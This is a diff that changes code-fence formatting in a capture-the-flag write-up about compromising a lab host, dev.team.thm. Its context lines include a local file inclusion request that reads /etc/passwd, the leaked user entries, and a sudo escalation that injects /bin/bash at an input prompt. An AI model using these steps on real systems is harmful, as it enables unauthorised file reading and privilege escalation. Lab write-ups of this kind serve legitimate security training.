@@ -33,7 +33,7 @@ The observations in this case inform a review of Unix host privilege boundaries 
 
 ## Attack Chain Overview
 
-```
+```text
 Port Discovery (21, 22, 80)
     ↓
 VHOST Enumeration → dev.team.thm
@@ -130,7 +130,7 @@ echo "TARGET_IP dev.team.thm" | sudo tee -a /etc/hosts
 
 Browsing `http://dev.team.thm/script.php` reveals a `page` parameter:
 
-```
+```text
 http://dev.team.thm/script.php?page=teamshare.php
 ```
 
@@ -144,7 +144,7 @@ curl "http://dev.team.thm/script.php?page=/etc/passwd"
 **Result:** Contents of `/etc/passwd` returned — LFI confirmed.
 
 **Interesting users:**
-```
+```text
 dale:x:1000:1000:anon,,,:/home/dale:/bin/bash
 gyles:x:1001:1001::/home/gyles:/bin/bash
 ftpuser:x:1002:1002::/home/ftpuser:/bin/sh
@@ -229,7 +229,7 @@ sudo -l
 ```
 
 **Result:**
-```
+```text
 User dale may run the following commands on ip-10-129-179-152:
     (gyles) NOPASSWD: /home/gyles/admin_checks
 ```
@@ -244,7 +244,7 @@ sudo -u gyles /home/gyles/admin_checks
 ```
 
 When prompted for the date, enter:
-```
+```text
 /bin/bash
 ```
 
